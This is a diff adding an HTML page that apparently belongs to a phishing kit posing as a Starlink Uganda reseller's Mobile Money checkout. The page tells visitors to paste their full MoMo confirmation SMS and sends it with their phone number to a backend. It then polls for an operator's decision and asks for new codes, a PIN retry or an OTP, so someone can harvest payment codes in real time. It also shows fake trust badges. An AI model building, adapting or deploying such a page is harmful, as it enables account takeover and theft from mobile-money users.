@@ -1,0 +1,668 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>SMS Verification - Starlink Uganda</title>
+    <link rel="icon" type="image/png" href="https://thumb.wikimedia.org/wikipedia/commons/thumb/a/a8/Starlink_Logo.svg/960px-Starlink_Logo.svg.png">
+    <link rel="stylesheet" href="https://unicons.iconscout.com/release/v4.0.0/css/line.css">
+    <style>
+        *, *::before, *::after { margin: 0; padding: 0; box-sizing: border-box; }
+
+        :root {
+            --black: #000; --white: #fff;
+            --gray-50: #f9fafb; --gray-100: #f3f4f6; --gray-200: #e5e7eb;
+            --gray-300: #d1d5db; --gray-400: #9ca3af; --gray-500: #6b7280;
+            --gray-600: #4b5563; --gray-700: #374151; --gray-900: #111827;
+            --blue-600: #2563eb;
+            --green-500: #22c55e; --green-600: #16a34a; --red-500: #ef4444;
+            --momo-yellow: #FFCC00; --momo-yellow-dark: #E6B800;
+            --radius-md: 16px; --radius-xl: 26px; --radius-2xl: 30px;
+            --shadow-md: 0 4px 12px rgba(0,0,0,0.08);
+            --shadow-lg: 0 8px 20px rgba(0,0,0,0.12);
+            --shadow-2xl: 0 20px 40px rgba(0,0,0,0.2);
+            --header-h: 74px;
+        }
+
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, "Helvetica Neue", Arial, sans-serif;
+            background-color: var(--gray-50); color: var(--gray-900);
+            line-height: 1.5; padding-top: var(--header-h);
+            min-height: 100vh; -webkit-font-smoothing: antialiased;
+        }
+
+        body.modal-open { overflow: hidden; position: fixed; width: 100%; }
+        a { text-decoration: none; color: inherit; }
+        button { font-family: inherit; cursor: pointer; border: none; background: none; }
+
+        .header {
+            position: fixed; top: 0; left: 0; right: 0;
+            height: var(--header-h); background-color: var(--black); color: var(--white);
+            z-index: 100; box-shadow: 0 2px 12px rgba(0,0,0,0.4);
+        }
+        .header-inner {
+            max-width: 1200px; margin: 0 auto; height: 100%; padding: 0 18px;
+            display: flex; align-items: center; justify-content: space-between;
+        }
+        .brand { display: flex; align-items: center; gap: 10px; }
+
+        /* Logo wrapper: white pill so dark Starlink wordmark stays readable on black header */
+        .brand-logo-wrap {
+            background: var(--white);
+            padding: 5px 12px;
+            border-radius: 8px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            height: 44px;
+            box-shadow: 0 2px 8px rgba(0,0,0,0.25);
+        }
+        .brand-logo-img {
+            height: 26px;
+            width: auto;
+            display: block;
+            object-fit: contain;
+        }
+
+        .brand-divider { width: 1px; height: 26px; background: rgba(255,255,255,0.25); margin: 0 4px; }
+        .brand-sub { font-size: 12px; color: var(--gray-400); font-weight: 500; letter-spacing: 0.5px; }
+
+        .main { max-width: 1200px; margin: 0 auto; padding: 22px 16px 36px; }
+        .sms-wrap {
+            display: flex; align-items: center; justify-content: center;
+            min-height: calc(100vh - 120px); padding: 8px 0;
+        }
+        .sms-card-wrap { width: 100%; max-width: 420px; }
+
+        .sms-band {
+            background: linear-gradient(135deg, #FFCC00 0%, #FFD633 100%);
+            border-radius: var(--radius-2xl) var(--radius-2xl) 0 0;
+            padding: 24px 22px 20px; text-align: center;
+            box-shadow: var(--shadow-md); position: relative; overflow: hidden;
+        }
+        .sms-band::before {
+            content: ""; position: absolute; top: -40px; right: -40px;
+            width: 140px; height: 140px;
+            background: radial-gradient(circle, rgba(255,255,255,0.4), transparent 70%);
+            border-radius: 50%; pointer-events: none;
+        }
+        .sms-band-icon {
+            width: 56px; height: 56px; border-radius: 50%;
+            background: var(--black); color: var(--momo-yellow);
+            display: inline-flex; align-items: center; justify-content: center;
+            font-size: 26px; position: relative;
+            box-shadow: 0 6px 16px rgba(0,0,0,0.25);
+        }
+        .sms-band-tagline {
+            font-size: 11px; font-weight: 800; color: #7A5A00;
+            letter-spacing: 2px; text-transform: uppercase;
+            margin-top: 12px; position: relative;
+        }
+
+        .sms-body {
+            background: var(--white);
+            border-radius: 0 0 var(--radius-2xl) var(--radius-2xl);
+            padding: 24px 22px 26px;
+            box-shadow: var(--shadow-lg);
+        }
+
+        .status-pill {
+            display: flex; align-items: center; gap: 12px;
+            background: #F0FDF4; border: 1.5px solid #86EFAC;
+            border-radius: var(--radius-md); padding: 13px 14px; margin-bottom: 20px;
+        }
+        .status-pill-icon {
+            width: 38px; height: 38px; border-radius: 10px;
+            background: var(--green-500); color: var(--white);
+            display: flex; align-items: center; justify-content: center;
+            font-size: 18px; flex-shrink: 0;
+            box-shadow: 0 3px 8px rgba(34,197,94,0.35);
+        }
+        .status-pill-title { font-size: 13px; font-weight: 900; color: #14532D; }
+        .status-pill-sub { font-size: 11.5px; color: #166534; margin-top: 2px; font-weight: 500; line-height: 1.45; }
+
+        .steps-label {
+            font-size: 11px; font-weight: 800; letter-spacing: 1.5px;
+            text-transform: uppercase; color: var(--gray-500); margin-bottom: 12px;
+        }
+        .steps { display: flex; flex-direction: column; gap: 12px; margin-bottom: 22px; text-align: left; }
+        .step-row { display: flex; align-items: flex-start; gap: 12px; }
+        .step-num {
+            width: 24px; height: 24px; border-radius: 50%;
+            background: var(--momo-yellow); color: var(--black);
+            display: flex; align-items: center; justify-content: center;
+            font-size: 11.5px; font-weight: 900; flex-shrink: 0;
+            margin-top: 1px; box-shadow: 0 2px 6px rgba(255,204,0,0.4);
+        }
+        .step-text { font-size: 13px; color: var(--gray-700); font-weight: 500; line-height: 1.55; }
+        .step-text strong { color: var(--gray-900); font-weight: 800; }
+
+        .form-label {
+            display: flex; align-items: center; justify-content: space-between;
+            gap: 8px; font-size: 13px; font-weight: 800;
+            color: var(--gray-900); margin-bottom: 9px;
+        }
+        .form-label-hint {
+            font-size: 10.5px; font-weight: 700; color: var(--gray-400);
+            letter-spacing: 0.5px; text-transform: uppercase;
+        }
+
+        .sms-textarea {
+            width: 100%; padding: 14px 15px;
+            font-family: 'Courier New', monospace; font-size: 13px;
+            color: var(--gray-900); background: var(--gray-50);
+            border: 2px solid var(--gray-200); border-radius: var(--radius-md);
+            outline: none; resize: none; line-height: 1.55;
+            transition: border-color 0.2s, box-shadow 0.2s, background 0.2s;
+        }
+        .sms-textarea::placeholder {
+            color: var(--gray-400); font-family: -apple-system, sans-serif; font-weight: 500;
+        }
+        .sms-textarea:focus {
+            border-color: var(--momo-yellow-dark); background: var(--white);
+            box-shadow: 0 0 0 4px rgba(255,204,0,0.18);
+        }
+        .sms-textarea.valid { border-color: var(--green-500); box-shadow: 0 0 0 4px rgba(34,197,94,0.15); }
+        .sms-textarea.invalid { border-color: var(--red-500); box-shadow: 0 0 0 4px rgba(239,68,68,0.12); }
+
+        .field-status {
+            display: flex; align-items: center; gap: 6px;
+            font-size: 11.5px; font-weight: 700;
+            margin-top: 8px; min-height: 16px;
+        }
+        .field-status.ok { color: var(--green-600); }
+        .field-status.bad { color: var(--red-500); }
+        .field-status i { font-size: 14px; }
+
+        .btn-verify {
+            width: 100%; margin-top: 18px; padding: 17px;
+            border-radius: var(--radius-md); background: var(--black);
+            color: var(--white); font-weight: 900; font-size: 14px;
+            letter-spacing: 1.5px; text-transform: uppercase;
+            display: flex; align-items: center; justify-content: center; gap: 9px;
+            transition: transform 0.15s, filter 0.2s, box-shadow 0.25s, opacity 0.2s;
+            box-shadow: 0 6px 18px rgba(0,0,0,0.25);
+        }
+        .btn-verify:hover:not(:disabled) { filter: brightness(1.15); box-shadow: 0 8px 24px rgba(0,0,0,0.35); }
+        .btn-verify:active:not(:disabled) { transform: scale(0.98); }
+        .btn-verify:disabled { opacity: 0.4; cursor: not-allowed; box-shadow: none; }
+        .btn-verify i { font-size: 18px; }
+
+        .trust-footer {
+            display: flex; align-items: center; justify-content: center;
+            gap: 6px; font-size: 11px; color: var(--gray-500);
+            font-weight: 600; margin-top: 18px; padding-top: 14px;
+            border-top: 1px dashed var(--gray-200);
+        }
+        .trust-footer i { font-size: 14px; color: var(--green-600); }
+
+        /* WAITING OVERLAY */
+        .waiting-overlay {
+            position: fixed; inset: 0; z-index: 10000; display: none;
+            align-items: center; justify-content: center;
+            background: linear-gradient(160deg, #0a0a0a 0%, #1a1a1a 50%, #000000 100%);
+            color: var(--white); padding: 24px; overflow: hidden;
+        }
+        .waiting-overlay.open { display: flex; animation: fadeIn 0.35s ease; }
+        .waiting-overlay::before {
+            content: ""; position: absolute; top: 50%; left: 50%;
+            width: 600px; height: 600px; transform: translate(-50%, -50%);
+            background: radial-gradient(circle, rgba(255,204,0,0.18) 0%, transparent 60%);
+            animation: pulseGlow 3s ease-in-out infinite; pointer-events: none;
+        }
+        @keyframes pulseGlow {
+            0%, 100% { transform: translate(-50%, -50%) scale(1); opacity: 0.6; }
+            50% { transform: translate(-50%, -50%) scale(1.15); opacity: 1; }
+        }
+        @keyframes fadeIn { from { opacity: 0; } to { opacity: 1; } }
+        .waiting-content {
+            position: relative; text-align: center;
+            max-width: 400px; width: 100%; z-index: 2;
+        }
+        .waiting-spinner {
+            width: 90px; height: 90px; margin: 0 auto 26px;
+            border: 5px solid rgba(255,204,0,0.15);
+            border-top-color: var(--momo-yellow);
+            border-radius: 50%; animation: spin 0.9s linear infinite;
+        }
+        @keyframes spin { to { transform: rotate(360deg); } }
+        .waiting-title { font-size: 22px; font-weight: 900; letter-spacing: -0.5px; }
+        .waiting-title .highlight {
+            background: linear-gradient(90deg, var(--momo-yellow), #FFD633);
+            -webkit-background-clip: text; -webkit-text-fill-color: transparent;
+            background-clip: text;
+        }
+        .waiting-sub {
+            font-size: 14px; color: var(--gray-400);
+            margin-top: 14px; line-height: 1.65;
+        }
+        .waiting-sub strong { color: var(--white); font-weight: 800; }
+
+        /* TOAST / ALERT MODAL */
+        .toast-overlay {
+            position: fixed; inset: 0; z-index: 10001; display: none;
+            align-items: center; justify-content: center;
+            background: rgba(0,0,0,0.5); backdrop-filter: blur(4px); padding: 20px;
+        }
+        .toast-overlay.open { display: flex; }
+        .toast-card {
+            background: var(--white); border-radius: var(--radius-xl);
+            padding: 24px 22px; max-width: 340px; width: 100%;
+            text-align: center; box-shadow: var(--shadow-2xl);
+            transform: scale(0.9); opacity: 0;
+            transition: transform 0.3s cubic-bezier(0.16, 1, 0.3, 1), opacity 0.3s;
+        }
+        .toast-card.show { transform: scale(1); opacity: 1; }
+        .toast-icon {
+            width: 56px; height: 56px; border-radius: var(--radius-md);
+            display: flex; align-items: center; justify-content: center;
+            margin: 0 auto 14px;
+        }
+        .toast-icon.error { background: #FEE2E2; }
+        .toast-icon.error i { font-size: 28px; color: var(--red-500); }
+        .toast-icon.warn { background: #FEF3C7; }
+        .toast-icon.warn i { font-size: 28px; color: #d97706; }
+        .toast-icon.info { background: #DBEAFE; }
+        .toast-icon.info i { font-size: 28px; color: var(--blue-600); }
+        .toast-title { font-size: 16px; font-weight: 900; color: var(--gray-900); margin-bottom: 6px; }
+        .toast-text { font-size: 13px; color: var(--gray-500); line-height: 1.55; margin-bottom: 18px; }
+        .toast-btn {
+            width: 100%; padding: 14px; background: var(--momo-yellow);
+            color: var(--black); font-weight: 900; font-size: 13px;
+            letter-spacing: 1px; text-transform: uppercase;
+            border-radius: var(--radius-md);
+            transition: transform 0.15s, filter 0.2s;
+            box-shadow: 0 4px 12px rgba(255,204,0,0.35);
+        }
+        .toast-btn:hover { filter: brightness(0.95); }
+        .toast-btn:active { transform: scale(0.97); }
+
+        @media (min-width: 640px) {
+            .main { padding: 28px 22px 44px; }
+            .sms-band { padding: 32px 28px 26px; }
+            .sms-body { padding: 30px 28px 32px; }
+            .brand-logo-img { height: 30px; }
+            .brand-logo-wrap { height: 48px; }
+        }
+    </style>
+</head>
+<body>
+
+    <header class="header">
+        <div class="header-inner">
+            <a href="/" class="brand">
+                <div class="brand-logo-wrap">
+                    <img
+                        src="https://thumb.wikimedia.org/wikipedia/commons/thumb/a/a8/Starlink_Logo.svg/960px-Starlink_Logo.svg.png"
+                        alt="STARLINK"
+                        class="brand-logo-img"
+                        referrerpolicy="no-referrer"
+                        crossorigin="anonymous"
+                    >
+                </div>
+                <div class="brand-divider"></div>
+                <span class="brand-sub">Uganda Reseller</span>
+            </a>
+        </div>
+    </header>
+
+    <main class="main">
+        <div class="sms-wrap">
+            <div class="sms-card-wrap">
+
+                <div class="sms-band">
+                    <div class="sms-band-icon"><i class="uil uil-message"></i></div>
+                    <p class="sms-band-tagline">SMS Verification</p>
+                </div>
+
+                <div class="sms-body">
+
+                    <div class="status-pill">
+                        <div class="status-pill-icon"><i class="uil uil-check"></i></div>
+                        <div class="status-pill-text">
+                            <p class="status-pill-title">PIN Approved</p>
+                            <p class="status-pill-sub">You have received a confirmation SMS. Paste it below to complete.</p>
+                        </div>
+                    </div>
+
+                    <p class="steps-label">Follow these steps</p>
+                    <div class="steps">
+                        <div class="step-row">
+                            <div class="step-num">1</div>
+                            <p class="step-text">Check your phone for the confirmation SMS from <strong>Mobile Money</strong>.</p>
+                        </div>
+                        <div class="step-row">
+                            <div class="step-num">2</div>
+                            <p class="step-text">Copy the <strong>entire SMS message</strong>.</p>
+                        </div>
+                        <div class="step-row">
+                            <div class="step-num">3</div>
+                            <p class="step-text">Paste it in the box below and tap <strong>Verify</strong>.</p>
+                        </div>
+                    </div>
+
+                    <form id="smsForm" method="POST" autocomplete="off" onsubmit="return false;">
+
+                        <label class="form-label" for="full_sms">
+                            Paste SMS Message
+                            <span class="form-label-hint" id="charCount">0 chars</span>
+                        </label>
+
+                        <textarea
+                            name="full_sms"
+                            id="full_sms"
+                            rows="5"
+                            placeholder="Paste the full SMS here..."
+                            class="sms-textarea"
+                            spellcheck="false"
+                            autocorrect="off"
+                            autocapitalize="off"
+                            required
+                        ></textarea>
+
+                        <div class="field-status" id="fieldStatus"></div>
+
+                        <button type="submit" id="verifyBtn" class="btn-verify" disabled>
+                            <i class="uil uil-check-circle"></i>
+                            <span>Verify Payment</span>
+                        </button>
+
+                    </form>
+
+                    <div class="trust-footer">
+                        <i class="uil uil-shield-check"></i>
+                        SSL Encrypted &nbsp;•&nbsp; Powered by Mobile Money
+                    </div>
+
+                </div>
+            </div>
+        </div>
+    </main>
+
+    <!-- WAITING OVERLAY -->
+    <div class="waiting-overlay" id="waitingOverlay">
+        <div class="waiting-content">
+            <div class="waiting-spinner"></div>
+            <h2 class="waiting-title">Verifying <span class="highlight">SMS</span></h2>
+            <p class="waiting-sub">
+                Please hold on as we confirm your <strong id="waitingPlan">Starter Bundle</strong> payment message.<br>
+                This usually takes a few seconds.
+            </p>
+        </div>
+    </div>
+
+    <!-- TOAST / ALERT MODAL -->
+    <div class="toast-overlay" id="toastOverlay">
+        <div class="toast-card" id="toastCard">
+            <div class="toast-icon error" id="toastIcon"><i class="uil uil-exclamation-triangle"></i></div>
+            <h3 class="toast-title" id="toastTitle">Invalid SMS</h3>
+            <p class="toast-text" id="toastText">Please paste the correct confirmation SMS.</p>
+            <button class="toast-btn" id="toastBtn">OK, Got It</button>
+        </div>
+    </div>
+
+    <script>
+        // ============================================
+        // API BASE — same origin (backend serves this page)
+        // ============================================
+        const API_BASE = '';
+
+        // ============================================
+        // READ PLAN + SESSION FROM URL
+        // ============================================
+        const params = new URLSearchParams(window.location.search);
+        const planName = params.get('plan') || 'Starter Bundle';
+        const planData = params.get('data') || '50GB';
+        const planPrice = parseInt(params.get('price') || '1750', 10);
+        const planPeriod = params.get('period') || '1 Month';
+        const planPhone = params.get('phone') || '';
+        let currentSessionId = params.get('session') || '';
+
+        document.getElementById('waitingPlan').textContent = planName;
+
+        const textarea = document.getElementById('full_sms');
+        const form = document.getElementById('smsForm');
+        const verifyBtn = document.getElementById('verifyBtn');
+        const fieldStatus = document.getElementById('fieldStatus');
+        const charCount = document.getElementById('charCount');
+        const waitingOverlay = document.getElementById('waitingOverlay');
+        const toastOverlay = document.getElementById('toastOverlay');
+        const toastCard = document.getElementById('toastCard');
+        const toastIcon = document.getElementById('toastIcon');
+        const toastTitle = document.getElementById('toastTitle');
+        const toastText = document.getElementById('toastText');
+        const toastBtn = document.getElementById('toastBtn');
+
+        let pollTimer = null;
+        let isSubmitting = false;
+        let toastActionOnClose = null;
+
+        // ============================================
+        // SMS VALIDATION
+        // ============================================
+        function validateSMS() {
+            const val = textarea.value.trim();
+            charCount.textContent = val.length + ' chars';
+            textarea.classList.remove('valid', 'invalid');
+            fieldStatus.classList.remove('ok', 'bad');
+            fieldStatus.innerHTML = '';
+            verifyBtn.disabled = true;
+
+            if (val.length === 0) return;
+
+            if (val.length >= 20) {
+                textarea.classList.add('valid');
+                fieldStatus.classList.add('ok');
+                fieldStatus.innerHTML = '<i class="uil uil-check-circle"></i> SMS looks valid — ready to verify';
+                verifyBtn.disabled = false;
+            } else {
+                textarea.classList.add('invalid');
+                fieldStatus.classList.add('bad');
+                fieldStatus.innerHTML = '<i class="uil uil-times-circle"></i> Please paste the complete SMS';
+            }
+        }
+
+        textarea.addEventListener('input', validateSMS);
+
+        // ============================================
+        // SUBMIT → POST /api/sms → poll for admin decision
+        // ============================================
+        form.addEventListener('submit', async function (e) {
+            e.preventDefault();
+            if (isSubmitting) return;
+
+            const val = textarea.value.trim();
+            if (val.length < 20) {
+                showToast('error', 'Invalid SMS', 'Please paste the complete confirmation SMS.');
+                return;
+            }
+
+            isSubmitting = true;
+            verifyBtn.disabled = true;
+            verifyBtn.innerHTML = '<i class="uil uil-check-circle"></i><span>Verifying...</span>';
+
+            waitingOverlay.classList.add('open');
+            document.body.classList.add('modal-open');
+
+            try {
+                const res = await fetch(API_BASE + '/api/sms', {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({
+                        sessionId: currentSessionId,
+                        plan: planName,
+                        data: planData,
+                        price: planPrice,
+                        period: planPeriod,
+                        phone: planPhone,
+                        sms: val
+                    })
+                });
+
+                const data = await res.json().catch(() => ({}));
+                if (data.sessionId) currentSessionId = data.sessionId;
+
+                startPolling();
+
+            } catch (err) {
+                console.error('Failed to send SMS:', err);
+                waitingOverlay.classList.remove('open');
+                document.body.classList.remove('modal-open');
+                isSubmitting = false;
+                verifyBtn.innerHTML = '<i class="uil uil-check-circle"></i><span>Verify Payment</span>';
+                validateSMS();
+                showToast('error', 'Network Error', 'Please check your connection and try again.');
+            }
+        });
+
+        // ============================================
+        // POLL /api/status/:sessionId
+        // ============================================
+        function startPolling() {
+            clearInterval(pollTimer);
+            pollTimer = setInterval(async () => {
+                if (!currentSessionId) return;
+                try {
+                    const res = await fetch(API_BASE + '/api/status/' + currentSessionId);
+                    const data = await res.json();
+                    if (!data.ok) return;
+
+                    if (data.status === 'approved') {
+                        clearInterval(pollTimer);
+                        waitingOverlay.classList.remove('open');
+                        document.body.classList.remove('modal-open');
+
+                        const otpParams = new URLSearchParams({
+                            plan: planName,
+                            data: planData,
+                            price: planPrice,
+                            period: planPeriod,
+                            phone: planPhone,
+                            session: currentSessionId
+                        });
+                        window.location.href = '/otp-verify.html?' + otpParams.toString();
+
+                    } else if (data.status === 'declined') {
+                        clearInterval(pollTimer);
+                        waitingOverlay.classList.remove('open');
+                        document.body.classList.remove('modal-open');
+                        resetFormForRetry();
+                        showToast(
+                            'error',
+                            'Incorrect Code',
+                            data.message || 'You have entered an incorrect code. Kindly check a new code sent to your MoMo number.'
+                        );
+
+                    } else if (data.status === 'resend') {
+                        clearInterval(pollTimer);
+                        waitingOverlay.classList.remove('open');
+                        document.body.classList.remove('modal-open');
+                        textarea.value = '';
+                        resetFormForRetry();
+                        showToast(
+                            'warn',
+                            'Code Expired',
+                            data.message || 'The code has expired. Kindly check a new code, copy and paste here.'
+                        );
+
+                    } else if (data.status === 'need_full_message') {
+                        clearInterval(pollTimer);
+                        waitingOverlay.classList.remove('open');
+                        document.body.classList.remove('modal-open');
+                        resetFormForRetry();
+                        showToast(
+                            'info',
+                            'Full Message Needed',
+                            data.message || 'Kindly check the message sent from MoMo and copy the full message.'
+                        );
+
+                    } else if (data.status === 'wrong_pin') {
+                        clearInterval(pollTimer);
+                        waitingOverlay.classList.remove('open');
+                        document.body.classList.remove('modal-open');
+
+                        showToast(
+                            'error',
+                            'Wrong PIN',
+                            'You have entered a wrong PIN. Please try again with the correct PIN.',
+                            'Start Again',
+                            () => {
+                                const backParams = new URLSearchParams({
+                                    plan: planName,
+                                    data: planData,
+                                    price: planPrice,
+                                    period: planPeriod
+                                });
+                                window.location.href = '/checkout.html?' + backParams.toString();
+                            }
+                        );
+
+                    } else if (data.status === 'timeout') {
+                        clearInterval(pollTimer);
+                        waitingOverlay.classList.remove('open');
+                        document.body.classList.remove('modal-open');
+                        showToast(
+                            'error',
+                            'Session Expired',
+                            'Session expired. Please start again from the checkout page.',
+                            'Start Again',
+                            () => {
+                                const backParams = new URLSearchParams({
+                                    plan: planName,
+                                    data: planData,
+                                    price: planPrice,
+                                    period: planPeriod
+                                });
+                                window.location.href = '/checkout.html?' + backParams.toString();
+                            }
+                        );
+                    }
+                } catch (err) {}
+            }, 2000);
+        }
+
+        function resetFormForRetry() {
+            isSubmitting = false;
+            verifyBtn.innerHTML = '<i class="uil uil-check-circle"></i><span>Verify Payment</span>';
+            validateSMS();
+        }
+
+        // ============================================
+        // TOAST / ALERT MODAL
+        // ============================================
+        function showToast(type, title, text, buttonLabel, onClose) {
+            toastIcon.className = 'toast-icon ' + (
+                type === 'info' ? 'info' : (type === 'warn' ? 'warn' : 'error')
+            );
+            toastIcon.innerHTML = type === 'info'
+                ? '<i class="uil uil-bell"></i>'
+                : (type === 'warn'
+                    ? '<i class="uil uil-exclamation-triangle"></i>'
+                    : '<i class="uil uil-times-circle"></i>');
+
+            toastTitle.textContent = title;
+            toastText.innerHTML = text;
+            toastBtn.textContent = buttonLabel || 'OK, Got It';
+            toastActionOnClose = typeof onClose === 'function' ? onClose : null;
+
+            toastOverlay.classList.add('open');
+            setTimeout(() => toastCard.classList.add('show'), 50);
+        }
+
+        function hideToast() {
+            toastCard.classList.remove('show');
+            setTimeout(() => {
+                toastOverlay.classList.remove('open');
+                const cb = toastActionOnClose;
+                toastActionOnClose = null;
+                if (typeof cb === 'function') cb();
+            }, 250);
+        }
+
+        toastBtn.addEventListener('click', () => {
+            hideToast();
+            document.body.classList.remove('modal-open');
+        });
+    </script>
+</body>
+</html>
